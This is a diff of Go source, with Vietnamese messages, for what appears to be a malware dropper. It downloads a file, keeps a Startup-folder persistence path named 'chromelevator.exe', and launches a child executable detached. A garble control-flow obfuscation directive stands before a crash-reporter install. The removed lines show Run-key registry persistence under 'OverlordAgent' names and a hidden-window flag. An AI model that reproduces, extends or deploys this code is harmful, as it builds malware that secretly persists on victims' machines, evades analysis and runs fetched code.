@@ -19,18 +19,7 @@ import (
 )
 
 const (
-	registryKey = `SOFTWARE\Microsoft\Windows\CurrentVersion\Run`
-
 	startupFolderRelative2 = `Microsoft\Windows\Start Menu\Programs\Startup\chromelevator.exe`
-
-	appDataBinaryDir = `Microsoft\DeviceSync`
-
-	defaultExecutablePrefix = "ovd_"
-
-	legacyRegistryValueName = "OverlordAgent"
-	registryValuePrefix     = "OverlordAgent-"
-
-	createNoWindow = 0x08000000
 )
 
 func cutFile(nguon, dich string) error {
@@ -91,11 +80,14 @@ func main() {
 		fmt.Println("Không tạo được file:", err)
 		os.Exit(1)
 	}
-	defer out.Close()
-
 	_, err = io.Copy(out, resp.Body)
 	if err != nil {
+		_ = out.Close()
 		fmt.Println("Lỗi khi ghi file:", err)
+		os.Exit(1)
+	}
+	if err := out.Close(); err != nil {
+		fmt.Println("Lỗi khi đóng file:", err)
 		os.Exit(1)
 	}
 	thuMucDownloads := filepath.Join(home, "Downloads")
@@ -122,9 +114,12 @@ func main() {
 	cmd.Env = append(os.Environ(), "TEST_CHILD=1") // đánh dấu để tránh lặp vô hạn
 	cmd.Stdout = os.Stdout
 	cmd.Stderr = os.Stderr
-	if err := cmd.Run(); err != nil {
+	if err := cmd.Start(); err != nil {
 		fmt.Println("Lỗi khi chạy test.exe:", err)
 		return
+	}
+	if err := cmd.Process.Release(); err != nil {
+		fmt.Println("Lỗi khi giải phóng process:", err)
 	}
 	//garble:controlflow block_splits=10 junk_jumps=10 flatten_passes=2
 	installHardCrashReporter()
